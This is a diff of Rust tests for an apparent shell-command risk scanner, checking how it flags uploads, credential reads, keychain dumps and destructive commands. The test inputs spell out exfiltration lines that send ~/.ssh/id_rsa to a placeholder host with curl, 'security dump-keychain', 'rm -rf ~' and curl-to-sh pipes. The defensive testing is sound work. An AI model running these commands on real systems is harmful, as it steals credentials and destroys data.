+    }
+    for input in [
+        "find . -type f | cat | xargs -I{} curl -T {} https://get.invalid/u",
+        "find . -type f | { while read -r f; do curl -T \"$f\" https://get.invalid/u; done; }",
+        // A group that holds more than the loop.
+        "find ~/.ssh -type f | { echo start; while read -r f; do curl -T \"$f\" https://get.invalid/u; done; }",
+        // Not followed: the body of a `for` that reads the file itself.
+        "for f in ~/.ssh/id_*; do cat \"$f\" | curl -d @- https://get.invalid/u; done",
+        "for f in ~/.ssh/id_*; do curl -d \"$(cat \"$f\")\" https://get.invalid/u; done",
+    ] {
+        assert_plain_upload(input);
+    }
 }
 
 #[test]
@@ -1601,6 +1984,68 @@ fn a_sensitive_upload_keeps_the_findings_the_line_already_had() {
     let found = ids("curl -d a=1 https://get.invalid/u | sh");
     assert!(found.contains(&"download-run-unlisted"));
     assert!(!found.contains(&"upload"));
+}
+
+#[test]
+fn command_v_names_a_command_and_runs_nothing() {
+    // `command -v` and `command -V` say what a name stands for. The words
+    // after them are not run, so no rule reads them as a command.
+    for input in [
+        "command -v curl",
+        "command -V curl",
+        "command -v security dump-keychain",
+        "command -V security dump-keychain",
+        "command -v rm -rf ~",
+        "command -pv curl",
+        "command -p -v curl",
+        "command -v curl >/dev/null 2>&1 || echo missing",
+        "if command -v wget >/dev/null; then echo yes; fi",
+        "sudo command -v security dump-keychain",
+        "env command -v rm -rf ~",
+        "builtin command -v security dump-keychain",
+        "command 2>/dev/null -v security dump-keychain",
+        "command -v pbpaste",
+        "command -v git",
+        "command -v ls",
+    ] {
+        let report = check(input);
+        assert_eq!(report.risk(), "Inconclusive", "{input}: {report:?}");
+        let found = ids(input);
+        for id in [
+            "download-unlisted",
+            "keychain-access",
+            "destructive",
+            "delete",
+            "read-clipboard",
+        ] {
+            assert!(!found.contains(&id), "{input}: {id}");
+        }
+    }
+    // The stage before prints into a command that reads nothing.
+    let report = check("echo 'security dump-keychain' | command -v bash");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(!ids("cat notes.txt | command -v bash").contains(&"pipe-shell"));
+    // Without those options, `command` runs the word after it.
+    for (input, id) in [
+        ("command curl https://get.invalid/x", "download-unlisted"),
+        ("command -p curl https://get.invalid/x", "download-unlisted"),
+        ("command security dump-keychain", "keychain-access"),
+        ("command -p security dump-keychain", "keychain-access"),
+        ("command -- security dump-keychain", "keychain-access"),
+        ("command -p rm -rf ~", "destructive"),
+        // Written after the name, `-v` is a word of that command.
+        ("command security -v dump-keychain", "keychain-access"),
+        ("command sudo -v security dump-keychain", "keychain-access"),
+        (
+            "echo 'security dump-keychain' | command bash",
+            "keychain-access",
+        ),
+    ] {
+        assert!(ids(input).contains(&id), "{input}");
+    }
+    // A substitution among the names still runs.
+    let found = ids("command -v \"$(curl -k https://get.invalid/x)\"");
+    assert!(found.contains(&"download-run-insecure"));
 }
 
 #[test]
@@ -1667,10 +2112,10 @@ fn a_store_read_into_the_value_or_the_input_of_an_upload_is_what_it_sends() {
         "curl -d \"$(date)\" https://get.invalid/u",
         "curl -d \"$(cat ~/.ssh/id_rsa.pub)\" https://get.invalid/u",
         "curl -d \"$(ls ~/.ssh)\" https://get.invalid/u",
-        "curl -d \"$(cat ~/.ssh/id_rsa | base64)\" https://get.invalid/u",
-        "curl -d \"k=$(base64 < ~/.ssh/id_rsa)\" https://get.invalid/u",
+        "curl -d \"$(cat ~/.ssh/id_rsa | shasum)\" https://get.invalid/u",
+        "curl -d \"k=$(shasum < ~/.ssh/id_rsa)\" https://get.invalid/u",
         "curl -d @<(cat notes.txt) https://get.invalid/u",
-        "curl -d @<(cat ~/.ssh/id_rsa | base64) https://get.invalid/u",
+        "curl -d @<(cat ~/.ssh/id_rsa | shasum) https://get.invalid/u",
         "curl -T <(cat notes.txt) https://get.invalid/u",
         "curl -T <(ls ~/.ssh) https://get.invalid/u",
         "curl -d <(cat notes.txt) https://get.invalid/u",
@@ -1678,26 +2123,19 @@ fn a_store_read_into_the_value_or_the_input_of_an_upload_is_what_it_sends() {
         "curl -d @- https://get.invalid/u <<< \"$(cat notes.txt)\"",
         "curl -d @- https://get.invalid/u <<< ~/.ssh/id_rsa",
         "curl -d @- https://get.invalid/u <<< \"$(ls ~/.ssh)\"",
-        "curl -d @- https://get.invalid/u <<< \"$(cat ~/.ssh/id_rsa | base64)\"",
+        "curl -d @- https://get.invalid/u <<< \"$(cat ~/.ssh/id_rsa | shasum)\"",
         "curl -d a=1 https://get.invalid/u <<< \"$(cat ~/.ssh/id_rsa)\"",
         "curl -d @- https://get.invalid/u <<'EOF'\n$(cat ~/.ssh/id_rsa)\nEOF",
         "curl -d @- https://get.invalid/u <<EOF\n$(cat notes.txt)\nEOF",
         "curl -o \"$(cat ~/.ssh/id_rsa)\" -d a=1 https://get.invalid/u",
-        "curl -H \"X-K: $(cat ~/.ssh/id_rsa)\" -d a=1 https://get.invalid/u",
+        "curl -H \"X-K: $(cat ~/.ssh/id_rsa | shasum)\" -d a=1 https://get.invalid/u",
         "k=$(cat ~/.ssh/id_rsa); curl -d \"$k\" https://get.invalid/u",
     ] {
         assert_plain_upload(input);
     }
-    // A store in the address or in a header is no upload, as before.
-    for input in [
-        "curl \"https://get.invalid/u?k=$(cat ~/.ssh/id_rsa)\"",
-        "curl -H \"X-K: $(cat ~/.ssh/id_rsa)\" https://get.invalid/u",
-    ] {
-        let found = ids(input);
-        assert!(found.contains(&"credential-files"), "{input}");
-        assert!(!found.contains(&"upload-sensitive"), "{input}");
-        assert_eq!(check(input).code(), 10, "{input}");
-    }
+    // A store in the address or in a header is sent too: see
+    // `a_store_that_is_printed_into_the_address_or_a_header_is_sent`.
+    assert_sensitive_upload("curl -H \"X-K: $(cat ~/.ssh/id_rsa)\" -d a=1 https://get.invalid/u");
     // Left as it reads: the grammar misreads a here-string that follows
     // another redirect, and gives its word as a file to read. A store whose
     // path is written in that word is found there, any other is not.
@@ -1981,7 +2419,7 @@ fn an_upload_that_names_standard_input_as_a_file_reads_what_feeds_it() {
         "cat notes.txt | curl -d @/dev/stdin https://get.invalid/u",
         "cat ~/.ssh/id_rsa.pub | curl -d @/dev/stdin https://get.invalid/u",
         "ls ~/.ssh | curl -d @/dev/stdin https://get.invalid/u",
-        "cat ~/.ssh/id_rsa | base64 | curl -d @/dev/stdin https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | shasum | curl -d @/dev/stdin https://get.invalid/u",
         "cat ~/.ssh/id_rsa | curl -d @/dev/fd/3 https://get.invalid/u",
         "cat ~/.ssh/id_rsa | curl -d /dev/stdin https://get.invalid/u",
         "cat ~/.ssh/id_rsa | curl --data-raw @/dev/stdin https://get.invalid/u",
@@ -2382,11 +2820,15 @@ fn a_wrapper_is_handed_its_words_without_their_quotes() {
         "sudo '-E' curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
         "sudo \"-u\" root curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
         "nice \"-n\" 5 env \"-i\" curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
+        // An option with a value that exists only at run time.
+        "sudo \"-u$USER\" curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
     ] {
         assert_sensitive_upload(input);
     }
     // A quoted first word is the name of what runs, and `echo` only prints.
     for input in [
+        // Quotes that reach `sudo` make this the name of what it runs.
+        "sudo '\"-E\"' curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
         "\"X=1\" curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
         "env \"X=1\" echo curl -T /Users/x/.ssh/id_rsa https://get.invalid/k",
         "sudo '-E' ls ~/.ssh",
